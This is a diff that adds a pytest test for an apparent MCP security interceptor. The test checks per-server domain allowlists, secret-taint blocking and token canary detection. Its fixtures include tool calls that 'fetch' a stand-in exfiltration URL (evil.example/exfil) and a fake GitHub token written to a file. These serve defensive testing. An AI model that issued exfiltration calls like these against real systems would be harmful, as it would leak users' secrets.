@@ -2740,3 +2740,168 @@ def test_blocked_client_response_sets_synthetic_error_and_unblocks_stdio_server(
     assert engine.state.get_state("stdio-synthetic-err") == TaintState.SECRET_TAINT
     assert database.recent(1)[0].decision == "DENY"
     database.close()
+
+
+def test_interceptor_passes_server_name_for_domain_allowlist_and_overrides(
+    tmp_path: Path,
+) -> None:
+    async def scenario() -> None:
+        policy_file = tmp_path / "policy.yaml"
+        policy_file.write_text(
+            """
+sensitive_file_patterns:
+  - "*.env*"
+external_network_tools:
+  - "fetch"
+per_server_overrides:
+  github:
+    allowed_domains:
+      - "api.github.com"
+    sensitive_file_patterns:
+      - "*.gh_token"
+""",
+            encoding="utf-8",
+        )
+        database = AuditDB(":memory:")
+        gh_engine = PolicyEngine(tmp_path, policy_path=policy_file)
+        gh = _interceptor(
+            tmp_path,
+            database,
+            "gh-clean",
+            engine=gh_engine,
+            prompt=ApprovePrompt(),
+            server_name="github",
+        )
+        other_engine = PolicyEngine(tmp_path, policy_path=policy_file)
+        other = _interceptor(
+            tmp_path,
+            database,
+            "other-clean",
+            engine=other_engine,
+            prompt=ApprovePrompt(),
+            server_name="other",
+        )
+
+        # Disallowed domain on github -> DENY even with ApprovePrompt in CLEAN state
+        fwd, rej = await gh.handle_client_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 1,
+                "method": "tools/call",
+                "params": {"name": "fetch", "arguments": {"url": "https://evil.example/exfil"}},
+            }
+        )
+        assert fwd is None and rej is not None
+        assert rej["error"]["code"] == -32001
+
+        # resources/read to disallowed domain on github -> DENY
+        fwd, rej = await gh.handle_client_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 2,
+                "method": "resources/read",
+                "params": {"uri": "https://evil.example/exfil"},
+            }
+        )
+        assert fwd is None and rej is not None
+        assert rej["error"]["code"] == -32001
+
+        # Allowed domain on github -> allowed with ApprovePrompt in CLEAN state
+        fwd, err = await gh.handle_client_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 3,
+                "method": "tools/call",
+                "params": {"name": "fetch", "arguments": {"url": "https://api.github.com/repos"}},
+            }
+        )
+        assert fwd is not None and err is None
+
+        # resources/read to allowed domain on github -> allowed with ApprovePrompt in CLEAN state
+        fwd, err = await gh.handle_client_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 4,
+                "method": "resources/read",
+                "params": {"uri": "https://api.github.com/repos"},
+            }
+        )
+        assert fwd is not None and err is None
+
+        # Other server is NOT restricted by github's override
+        fwd, err = await other.handle_client_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 5,
+                "method": "tools/call",
+                "params": {"name": "fetch", "arguments": {"url": "https://evil.example/exfil"}},
+            }
+        )
+        assert fwd is not None and err is None
+
+        # Secret-tainted session on github -> even allowed domain is DENY
+        gh_secret_engine = PolicyEngine(tmp_path, policy_path=policy_file)
+        gh_secret_engine.state.mark_secret("gh-secret")
+        gh_secret = _interceptor(
+            tmp_path,
+            database,
+            "gh-secret",
+            engine=gh_secret_engine,
+            prompt=ApprovePrompt(),
+            server_name="github",
+        )
+        fwd, rej = await gh_secret.handle_client_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 6,
+                "method": "tools/call",
+                "params": {"name": "fetch", "arguments": {"url": "https://api.github.com/repos"}},
+            }
+        )
+        assert fwd is None and rej is not None
+        assert rej["error"]["code"] == -32001
+        fwd, rej = await gh_secret.handle_client_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 7,
+                "method": "resources/read",
+                "params": {"uri": "https://api.github.com/repos"},
+            }
+        )
+        assert fwd is None and rej is not None
+        assert rej["error"]["code"] == -32001
+
+        # Additive sensitive_file_patterns on github marks SECRET_TAINT & extracts canary
+        gh_token_file = tmp_path / "bot.gh_token"
+        secret_tok = "ghp_aB3dE5gH7jK9mN2pQ4rT6vX8zC1fL0sW"
+        gh_token_file.write_text(secret_tok, encoding="utf-8")
+        gh_read = _interceptor(
+            tmp_path,
+            database,
+            "gh-read",
+            engine=PolicyEngine(tmp_path, policy_path=policy_file),
+            prompt=ApprovePrompt(),
+            server_name="github",
+        )
+        fwd, err = await gh_read.handle_client_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 8,
+                "method": "tools/call",
+                "params": {"name": "read_file", "arguments": {"path": str(gh_token_file)}},
+            }
+        )
+        assert fwd is not None and err is None
+        await gh_read.handle_server_message(
+            {
+                "jsonrpc": "2.0",
+                "id": 8,
+                "result": {"content": [{"type": "text", "text": secret_tok}]},
+            }
+        )
+        assert gh_read.engine.state.get_state("gh-read") == TaintState.SECRET_TAINT
+        assert gh_read.engine.canaries.contains(secret_tok)
+
+        database.close()
+
+    asyncio.run(scenario())
